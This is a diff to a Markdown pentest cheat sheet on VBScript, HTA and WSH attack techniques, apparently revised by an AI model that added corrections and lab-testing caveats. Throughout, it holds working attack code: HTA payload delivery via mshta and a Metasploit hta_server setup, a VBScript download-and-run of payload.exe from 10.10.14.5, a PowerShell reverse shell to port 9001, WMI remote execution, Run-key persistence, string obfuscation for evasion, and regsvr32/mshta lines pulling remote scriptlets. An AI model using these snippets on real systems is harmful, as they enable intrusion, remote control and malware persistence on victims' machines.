@@ -4,17 +4,22 @@
 
 VBScript (Visual Basic Script) runs via Windows Script Host (WSH) — `wscript.exe` (GUI) and `cscript.exe` (console). Primary use cases in offensive security: phishing payloads (.vbs, .hta, macro-based), Windows automation without PowerShell, WMI scripting, and legacy bypass techniques when PS is locked down.
 
-**Run:** `cscript.exe script.vbs` (console) / `wscript.exe script.vbs` (silent/GUI)
+**Run:** `cscript.exe script.vbs` (console) / `wscript.exe script.vbs` (no console; every `WScript.Echo` opens a dialog box)
 
 > [!note]
-> VBScript is disabled by default in Edge/IE and deprecated in Windows 11 24H2+. Still highly relevant for phishing (Office macros, .hta files) and older enterprise environments. HTA files run with elevated trust and full WScript access.
+> Microsoft deprecated VBScript in October 2023. In Windows 11 24H2 it is an optional feature (Feature on Demand) that is still on by default, with a later phase planned to turn it off by default and then remove it. Check the current dates before relying on it. Edge doesn't run VBScript at all. Office macros are **VBA**, a separate language and engine.
+>
+> HTA files run outside the browser sandbox, as the **current user**. They are not elevated and still go through UAC.
+
+> [!note] **Reviewed 2026-12-22, UNTESTED-WINDOWS (all snippets)**
+> No Windows host or script engine was available. Fixes come from reading the code, and the Metasploit module was checked in the installed framework. Test a snippet in your lab before using it on an engagement.
 
 ---
 
 ## HTA (HTML Application)
 
 ```html
-<!-- shell.hta — runs with full WSH privileges, bypasses browser security -->
+<!-- shell.hta — runs outside the browser sandbox, as the current user -->
 <html>
 <head>
 <script language="VBScript">
@@ -49,8 +54,12 @@ mshta \\10.10.14.5\share\shell.hta
 mshta C:\Temp\shell.hta
 
 # Metasploit HTA server
-use exploit/multi/handler
-use auxiliary/server/mshta
+use exploit/windows/misc/hta_server
+set SRVHOST 10.10.14.5
+set SRVPORT 8001
+set LHOST 10.10.14.5
+set LPORT 9001
+run      # serves the .hta and starts the handler; prints the URL to open
 ```
 
 ---
@@ -61,7 +70,7 @@ use auxiliary/server/mshta
 ' Download file
 Dim oHTTP, oStream
 Set oHTTP = CreateObject("MSXML2.XMLHTTP")
-oHTTP.Open "GET", "http://10.10.14.5:8000/payload.exe", False
+oHTTP.Open "GET", "http://10.10.14.5:8001/payload.exe", False
 oHTTP.Send
 
 Set oStream = CreateObject("ADODB.Stream")
@@ -75,8 +84,6 @@ oStream.Close
 Dim oShell
 Set oShell = CreateObject("WScript.Shell")
 oShell.Run "C:\Temp\payload.exe", 0, False
-
-' One-liner equivalent (certutil is simpler — this avoids it)
 ```
 
 ---
@@ -89,7 +96,7 @@ Dim oShell
 Set oShell = CreateObject("WScript.Shell")
 Dim cmd
 cmd = "powershell -nop -W hidden -noni -ep bypass -c """ & _
-      "$client=New-Object System.Net.Sockets.TCPClient('10.10.14.5',4444);" & _
+      "$client=New-Object System.Net.Sockets.TCPClient('10.10.14.5',9001);" & _
       "$stream=$client.GetStream();" & _
       "[byte[]]$bytes=0..65535|%{0};" & _
       "while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){" & _
@@ -115,9 +122,13 @@ oProcess.Create "cmd.exe /c whoami > C:\Temp\out.txt", Null, Null, Null
 ' Remote execution
 Set oWMI = GetObject("winmgmts:{impersonationLevel=impersonate}!\\" & _
            "TARGET\root\cimv2")
+Set oProcess = oWMI.Get("Win32_Process")   ' get it again: the old object still points at the local host
 oProcess.Create "powershell -ep bypass -c IEX(...)", Null, Null, Null
 
-' Query running processes
+' Create returns 0 on success (2 = access denied, 9 = path not found). There is no output,
+' so redirect to a file and read that. Remote use needs admin rights and RPC (135 + dynamic ports).
+
+' Query running processes (on whichever host oWMI points at)
 Dim oProcs, oProc
 Set oProcs = oWMI.ExecQuery("Select * From Win32_Process")
 For Each oProc In oProcs
@@ -128,6 +139,9 @@ Next
 ---
 
 ## Office Macro Payload (VBA)
+
+> [!warning] **Macros from the internet are blocked by default**
+> Since 2022, Office on Windows blocks VBA in files marked as coming from the internet (Mark of the Web), with no "Enable Content" button. Agree the delivery route with the client before building a macro test. The file must also be a macro-enabled type (`.docm`, `.xlsm`, or legacy `.doc`/`.xls`).
 
 ```vbscript
 ' Excel/Word macro — Auto-execute on open
@@ -172,7 +186,7 @@ WScript.Echo regVal
 oShell.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Update", _
                 "C:\Temp\payload.exe", "REG_SZ"
 
-' Delete registry key
+' Delete a registry value (end the path with \ to delete a key instead)
 oShell.RegDelete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Update"
 
 ' Read via WMI (more reliable for non-string types)
@@ -232,7 +246,7 @@ Next
 ' Current user
 Dim oNet
 Set oNet = CreateObject("WScript.Network")
-WScript.Echo oNet.UserName & "@" & oNet.UserDomain
+WScript.Echo oNet.UserDomain & "\" & oNet.UserName
 
 ' Computer name
 WScript.Echo oNet.ComputerName
@@ -272,10 +286,7 @@ Set oShell = CreateObject(Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr
 Dim s
 s = "pow" & "ersh" & "ell"
 
-' Variable variable function call
-Dim funcName
-funcName = "Run"
-CallByName oShell, funcName, vbMethod, "cmd.exe", 0
+' CallByName is VBA only; in VBScript it fails as an undefined function
 
 ' Execute encoded command (combine with PS encoder)
 oShell.Run "pow" & Chr(101) & "rshell -enc <BASE64>", 0, False
@@ -294,19 +305,13 @@ rem Execute JScript
 wscript.exe script.js
 cscript.exe script.js
 
-rem Execute HTA (highest privilege)
+rem Execute HTA (current user)
 mshta.exe shell.hta
 mshta.exe vbscript:Execute("CreateObject(""WScript.Shell"").Run ""cmd /c calc"",0:close")
 mshta.exe javascript:a=GetObject("script:http://10.10.14.5/payload.sct")
 
-rem Execute via rundll32
-rundll32.exe vbscript.dll,...
-
 rem Execute via regsvr32 (scriptlet)
 regsvr32 /s /n /u /i:http://10.10.14.5/payload.sct scrobj.dll
-
-rem CSC / InstallUtil (CLM bypass)
-C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /logtoconsole=false /U payload.exe
 ```
 
 ---
@@ -326,11 +331,19 @@ oShell.ShellExecute "powershell.exe", "-nop -ep bypass -c ""IEX...""", "", "open
 ' WScript.Shell alternate
 Set oShell = CreateObject("WScript.Shell")
 oShell.Exec "cmd.exe /c whoami"
-' (Exec shows console — use Run for hidden)
+' Exec flashes a console but gives you StdOut; Run can hide the window but returns only the exit code
 ```
 
 ---
 
+## Related
+
+- [[CSharp]]: InstallUtil, MSBuild and regasm, and what each one needs
+- [[Tools/Scripting/Powershell|PowerShell]], [[Tools/Scripting/JavaScript|JavaScript]]: the other Windows scripting options (JScript also runs under WSH)
+- [[osascript (AppleScript-JXA)]]: the closest macOS equivalent
+
+---
+
 *Created: 2026-03-13*
-*Updated: 2026-03-13*
-*Model: claude-sonnet-4-6*
+*Updated: 2026-12-22*
+*Model: claude-opus-5-6*
